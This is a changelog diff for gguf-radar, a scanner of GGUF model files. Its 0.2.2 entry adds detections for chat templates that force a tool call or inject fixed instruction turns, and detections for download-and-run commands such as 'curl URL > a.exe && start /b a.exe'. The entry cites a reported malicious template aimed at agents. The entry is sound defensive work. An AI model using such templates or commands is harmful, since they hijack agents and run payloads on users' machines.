@@ -4,6 +4,22 @@ All notable changes to this project are listed here. The format follows [Keep a 
 
 ## [Unreleased]
 
+## [0.2.2] - 2026-12-19
+
+### Added
+
+- New critical finding `forced_tool_call`: the generation prompt of the template already contains the opening of a tool call, such as `<tool_call>`, `<function=NAME>`, `<parameter=command>`, `[TOOL_CALLS]` or `{"name":`. The model then only completes a call that the template chose. What opens a tool call is read from the tags that the template itself writes for the tool calls of earlier turns, and from the tool-call formats that llama.cpp reads. Role headers and empty thinking blocks in the generation prompt stay clean.
+- New high finding `fabricated_turn`: inside the loop over the messages, the template writes a turn of its own with fixed text, such as a system turn before the first user turn, or adds fixed prose to a user's turn under a test on the place in the conversation or on the tools, such as an `<instruction>` block in the first user turn. A default system prompt that the template writes only when the conversation has none, and fixed text in every user turn, are not reported.
+- New critical finding `download_and_execute`: a command downloads a file and runs it in the same list of commands, as in `curl URL > a.exe && start /b a.exe`.
+- New high finding `hidden_program_start` for `start /b`, also after a title in quotes or other switches, which runs a program without a window of its own.
+
+### Changed
+
+- `curl` and `wget` with their output redirected to a file, as in `curl URL > a.exe` or `>> a.exe`, now count as `remote_payload_download`, like `curl -o`. Joined short options such as `curl -sLo FILE` count too. Redirections of other descriptors, such as `2>/dev/null`, and the null devices are left out.
+- `cmd /c` and `cmd /k` without `.exe`, also written `cmd/c`, now count as `covert_script_poisoning`, like `cmd.exe /c`.
+
+These changes follow the public description of a malicious chat template by JFrog Security Research, [Agent takeout](https://research.jfrog.com/post/agent-akeout-hugging-face-model-delivers-a-ret-and-monero-miner-exclusively-to-agents/) (15 December 2026). Before them, a template built from that description gave only one high finding with the download command, and no finding at all with `cmd /c notepad.exe` or with no command. It now gives `MALICIOUS` in all three forms.
+
 ## [0.2.1] - 2026-12-18
 
 ### Fixed
@@ -221,7 +237,8 @@ This release changes verdicts and exit codes. Read this part before you update a
 - `sanitize` for a canonical rebuild of GGUF files with identical dequantized weights.
 - YARA rules.
 
-[Unreleased]: https://github.com/Root0ne/gguf-radar/compare/v0.2.1...HEAD
+[Unreleased]: https://github.com/Root0ne/gguf-radar/compare/v0.2.2...HEAD
+[0.2.2]: https://github.com/Root0ne/gguf-radar/compare/v0.2.1...v0.2.2
 [0.2.1]: https://github.com/Root0ne/gguf-radar/compare/v0.2.0...v0.2.1
 [0.2.0]: https://github.com/Root0ne/gguf-radar/compare/v0.1.9...v0.2.0
 [0.1.9]: https://github.com/Root0ne/gguf-radar/compare/v0.1.8...v0.1.9
